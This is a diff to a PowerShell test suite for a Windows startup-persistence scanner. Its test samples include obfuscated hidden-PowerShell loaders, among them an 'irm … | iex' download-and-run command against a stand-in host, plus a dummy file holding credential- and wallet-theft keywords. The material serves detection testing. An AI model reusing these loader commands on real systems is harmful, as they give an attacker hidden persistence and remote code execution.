@@ -8,7 +8,7 @@ param([switch]$SaveResults)
 
 $ErrorActionPreference = 'Stop'
 $root = Split-Path $PSScriptRoot
-foreach ($part in 'Read-Windows', 'Unscramble', 'Find-Trail', 'Snapshot', 'Report') { . "$root\src\$part.ps1" }
+foreach ($part in 'Rules', 'Unscramble', 'Read-Windows', 'Read-Running', 'Find-Trail', 'Snapshot', 'Report', 'Daily') { . "$root\src\$part.ps1" }
 
 $script:right = 0; $script:wrong = 0
 function Test-That ([string]$What, [scriptblock]$Try) {
@@ -36,7 +36,7 @@ function Get-Xored ([byte[]]$Bytes, [int]$Key) { , [byte[]]($Bytes | ForEach-Obj
 # A PC with one startup command, some variables, and nothing else.
 function New-Pc ([string]$Command, [Collections.IDictionary]$Variables = @{}, [string]$Kind = 'Startup entry') {
     [pscustomobject]@{
-        Time = Get-Date; Admin = $false; OtherTasks = 0; Unread = @()
+        Time = Get-Date; Admin = $false; OtherTasks = 0; Unread = @(); WeakSpots = @()
         Entries   = @(if ($Command) { New-Entry $Kind 'HKCU\Software\Microsoft\Windows\CurrentVersion\Run' 'Sample' $Command 'At sign-in' })
         Variables = @(foreach ($name in $Variables.Keys) { [pscustomobject]@{ Place = 'HKCU\Environment'; Name = $name; Value = $Variables[$name] } })
     }
@@ -76,7 +76,7 @@ $tricks = @(
     @{ Trick = 'Downloads its script at every start';            Pc = New-Pc 'powershell -w hidden -c "irm https://example.invalid/a | iex"' }
     @{ Trick = 'XOR with the number somewhere else';            Pc = New-Pc 'powershell -c "$k=35;$b=[Convert]::FromBase64String($env:boot)|%{[char]($_ -bxor $k)};iex(-join $b)"' @{ boot = (ConvertTo-B64 (Get-Xored $utf8 35)) } }
     @{ Trick = 'Words put in order with -f';                     Pc = New-Pc 'powershell -c "&(''{1}{0}''-f''x'',''ie'') $env:boot"' @{ boot = $payload } }
-    @{ Trick = 'A script file in a normal folder';               Pc = New-Pc 'wscript.exe C:\Users\Public\Documents\update.js' }
+    @{ Trick = 'A script in a folder for everybody';             Pc = New-Pc 'wscript.exe C:\Users\Public\Documents\update.js' }
     @{ Trick = 'A program file with a harmless name';            Pc = New-Pc 'C:\Users\Sample\AppData\Roaming\WinHelper\helper.exe' }
 )
 
@@ -99,10 +99,23 @@ $innocent = @(
     @{ What = 'A maker''s support tool';                 Pc = New-Pc 'rundll32.exe C:\Windows\system32\sample.dll,StartWatching' }
 )
 
+. "$PSScriptRoot\Places.ps1"
+
 # --- Tests ---------------------------------------------------------------------------------------------------------
+
+function Get-Answer ($Samples) {
+    foreach ($sample in $Samples) {
+        foreach ($entry in $sample.Pc.Entries) { Add-FileFact $entry }
+        $found = @(Find-Trouble $sample.Pc)
+        $level = if ($found) { $found[0].Level } else { 'Normal' }
+        Write-Host ('  {0,-12} {1}' -f $level, $sample.What)
+        [pscustomobject]@{ What = $sample.What; Level = $level }
+    }
+}
 
 Write-Host "`nHidden scripts"
 $caught = foreach ($sample in $tricks) {
+    foreach ($entry in $sample.Pc.Entries) { Add-FileFact $entry }
     $found = @(Find-Trouble $sample.Pc)
     $level = if ($found) { $found[0].Level } else { 'Missed' }
     $read  = [bool](@($found.Steps.Text) -match 'hello from the hidden script')
@@ -111,17 +124,19 @@ $caught = foreach ($sample in $tricks) {
 }
 
 Write-Host "`nInnocent things"
-$flagged = foreach ($sample in $innocent) {
-    $found = @(Find-Trouble $sample.Pc)
-    $level = if ($found) { $found[0].Level } else { 'Normal' }
-    Write-Host ('  {0,-12} {1}' -f $level, $sample.What)
-    [pscustomobject]@{ What = $sample.What; Level = $level }
-}
+$flagged = @(Get-Answer $innocent) + @(Get-Answer $normal)
+
+Write-Host "`nOther places"
+$placed = @(Get-Answer $places)
 
 Write-Host "`nRules"
 $expected = Import-PowerShellDataFile "$PSScriptRoot\expected.psd1"
 foreach ($row in $caught)  { Test-That "Hidden: $($row.Trick)" { "$($row.Level), $(if ($row.Read) { 'read' } else { 'not read' })" -eq $expected.Hidden[$row.Trick] } }
-foreach ($row in $flagged) { Test-That "Innocent: $($row.What)" { $row.Level -eq $expected.Innocent[$row.What] } }
+foreach ($row in $placed)  { Test-That "Place: $($row.What)" { $row.Level -eq $expected.Places[$row.What] } }
+foreach ($row in $flagged) { Test-That "Innocent: $($row.What)" { $row.Level -eq "$($expected.Innocent[$row.What])$($expected.Normal[$row.What])" } }
+
+Test-That 'Hidden code counts for its variable, two layers deep' { 'variable' -in @(Find-Trouble ($tricks | Where-Object Trick -eq 'Base64 twice').Pc)[0].Clues.id }
+Test-That 'PATH does not count, even if a hidden script uses it' { 'variable' -notin @(Find-Trouble ($normal | Where-Object What -like 'Helper of an app*').Pc)[0].Clues.id }
 
 Write-Host "`nReading"
 # A copy of the real keys in a place where Windows starts nothing. It is taken away again right after.
@@ -144,6 +159,49 @@ Test-That 'The special logon variable counts as a startup command' { $command['U
 Test-That 'From the registry to the alarm'                      { $all = @(Find-Trouble $planted); $all[0].Level -eq 'Alarm' -and $all[0].Entry.Name -eq 'Sample' }
 Test-That 'Code that is saved as bytes is found'                { @(Find-Trouble $planted).Entry.Name -contains 'bytes' }
 Test-That 'The test key is gone again'                          { -not [Microsoft.Win32.Registry]::CurrentUser.OpenSubKey($testKey.TrimEnd('\')) }
+
+Write-Host "`nFiles"
+# Real files, but harmless ones. The shortcut with the blanks stays in memory, because Windows Defender stops such a file.
+$folder = Join-Path ([IO.Path]::GetTempPath()) "startup-trail-files-$PID"
+New-Item -ItemType Directory $folder | Out-Null
+try {
+    $shell = New-Object -ComObject WScript.Shell
+    $link  = $shell.CreateShortcut("$folder\Invoice.lnk")
+    $link.TargetPath = "$env:windir\System32\notepad.exe"; $link.Arguments = 'notes.txt'; $link.Save()
+    Test-That 'A real shortcut is read'                { $read = Read-Shortcut "$folder\Invoice.lnk" $shell; $read.Command -match 'notepad\.exe notes\.txt$' -and -not $read.Facts }
+    Test-That 'Blanks that hide a command are noticed' { $read = ConvertFrom-Shortcut 'cmd.exe' ((' ' * 300) + '/c echo hello'); $read.Facts -contains 'padding' -and $read.Command -eq 'cmd.exe  /c echo hello' }
+    [IO.File]::WriteAllText("$folder\words.exe", 'Login Data ... wallet.dat ... https://api.telegram.org/bot0')
+    $entry = New-Entry 'Running program' 'x' 'x' "`"$folder\words.exe`"" 'Running now'; Add-FileFact $entry
+    Test-That 'The words inside an unsigned file are read' { $entry.Signed -eq 'no' -and 'file-passwords' -in $entry.Facts -and 'file-sends' -in $entry.Facts }
+    [IO.File]::WriteAllText("$folder\go.ps1", 'Write-Output "hello from the script file"')
+    $script = New-Pc "powershell -w hidden -File `"$folder\go.ps1`""; Add-FileFact $script.Entries[0]
+    Test-That 'A script file that a command starts is opened' { $all = @(Find-Trouble $script); $all[0].Steps.Kind -contains 'file' -and "$($all[0].Steps.Text)" -match 'hello from the script file' }
+}
+finally { Remove-Item -LiteralPath $folder -Recurse }
+Test-That 'A program of Windows counts as signed' { (Get-Signed "$env:windir\explorer.exe") -eq 'yes' }
+Test-That 'The file behind a command is found' {
+    (Get-CommandFile '"C:\Program Files\A b\c.exe" /x') -eq 'C:\Program Files\A b\c.exe' -and (Get-CommandFile 'C:\Program Files\A b\c.exe /x') -eq 'C:\Program Files\A b\c.exe' -and
+    (Get-CommandFile 'rundll32.exe C:\Users\Public\a.dat,Start') -eq 'C:\Users\Public\a.dat' -and (Get-CommandFile 'notepad') -eq ''
+}
+Test-That 'Versions are compared as numbers' { (Test-Older '7.9.0' '7.13') -and -not (Test-Older '7.20.0' '7.13') -and -not (Test-Older '26.06' '25.0') -and -not (Test-Older '' '7.13') }
+Test-That 'It knows where only an administrator can write' { -not (Test-Open 'C:\Program Files\A\a.exe') -and (Test-Open 'C:\Windows\Temp\a.exe') -and (Test-Open 'C:\ProgramData\a.exe') }
+
+Write-Host "`nDaily check"
+$own = Get-DailyCommand 'C:\Tools\startup-trail'
+Test-That 'It leaves out its own command'      { -not (Find-Trouble (New-Pc $own) $own) }
+Test-That 'One other letter, and it is judged' { @(Find-Trouble (New-Pc ($own -replace 'Check-Startup', 'Check-Startup2')) $own).Count -eq 1 }
+$seen = Join-Path ([IO.Path]::GetTempPath()) "startup-trail-seen-$PID.json"
+try {
+    $sick = @(Find-Trouble (New-Place 'Running program' $from))
+    $sick[0].Entry.Name = 'powershell.exe (number 12)'
+    Test-That 'A new finding is news'                             { @(Get-News $sick $seen).Count -eq 1 }
+    $sick[0].Entry.Name = 'powershell.exe (number 99)'
+    Test-That 'The same one is no news, even with another number' { @(Get-News $sick $seen).Count -eq 0 }
+    $sick[0].Entry.Command += ' -other'
+    Test-That 'Another command of the same program is news'       { @(Get-News $sick $seen).Count -eq 1 }
+    Test-That 'The list holds no commands'                        { [IO.File]::ReadAllText($seen) -notmatch 'hidden|powershell' }
+}
+finally { Remove-Item -LiteralPath $seen -ErrorAction SilentlyContinue }
 
 Write-Host "`nTexts made to cause trouble"
 $zeros = New-Object byte[] 50MB
@@ -171,6 +229,11 @@ Test-That 'Web code in a name is shown as text, not run'     { $page -notmatch '
 Test-That 'Addresses of malware can''t be clicked'           { $page -match 'hxxp://example\.invalid' -and $page -notmatch 'http://example' }
 Test-That 'A long secret in a variable is not shown'         { $page -notmatch 'S3cretKey' -and $page -match 'letters, not shown' }
 Test-That 'The report has the hidden script in it'           { $page -match 'hello from the hidden script' }
+Test-That 'Old software gets its own part, and only if there is any' {
+    $spot = [pscustomobject]@{ Name = 'WinRAR 7.01'; Text = 'Old.'; Cve = 'CVE-2025-8088'; Exploited = $true }
+    $old = New-Pc 'C:\Tools\clock.exe'; $old.WeakSpots = @($spot); $none = New-Pc 'C:\Tools\clock.exe'; $none.WeakSpots = $null
+    (New-Report $old @() $null) -match 'Doors to close.*WinRAR 7\.01.*used in real attacks' -and (New-Report $none @() $null) -notmatch 'Doors to close'
+}
 Test-That 'A place that could not be read is in the report'  { $evil.Unread = @('A closed key'); (New-Report $evil @() $null) -match 'What I could not read.*A closed key' }
 
 Write-Host "`nSnapshot"
@@ -208,13 +271,16 @@ Write-Host "Tests: $($script:right) right, $($script:wrong) wrong."
 
 if ($SaveResults) {
     $lines = @(
-        '# What it catches and what it misses', ''
+        '# What it catches and what it misses on Windows', ''
         'Written by `tests\Run-Tests.ps1 -SaveResults`. The samples are made up and harmless. The hidden script only says hello.', ''
         "| | Alarm | Look closer | Nothing |", '|---|---|---|---|'
         "| $($caught.Count) ways to hide a script | $alarms | $looks | $missed |"
+        "| $($placed.Count) other places | $(@($placed | Where-Object Level -eq 'Alarm').Count) | $(@($placed | Where-Object Level -eq 'Look closer').Count) | $(@($placed | Where-Object Level -eq 'Normal').Count) |"
         "| $($flagged.Count) innocent things | $falseA | $falseL | $($flagged.Count - $falseA - $falseL) |", ''
         '## Ways to hide a script', '', '| Way | Result | Could it read the script? |', '|---|---|---|'
         foreach ($row in $caught) { "| $($row.Trick -replace '\|', '\|') | $($row.Level) | $(if ($row.Read) { 'Yes' } else { 'No' }) |" }
+        '', '## Other places', '', '| Place | Result |', '|---|---|'
+        foreach ($row in $placed) { "| $($row.What) | $(if ($row.Level -eq 'Normal') { 'Nothing' } else { $row.Level }) |" }
         '', '## Innocent things', '', '| Thing | Result |', '|---|---|'
         foreach ($row in $flagged) { "| $($row.What) | $(if ($row.Level -eq 'Normal') { 'Nothing' } else { $row.Level }) |" }
     )
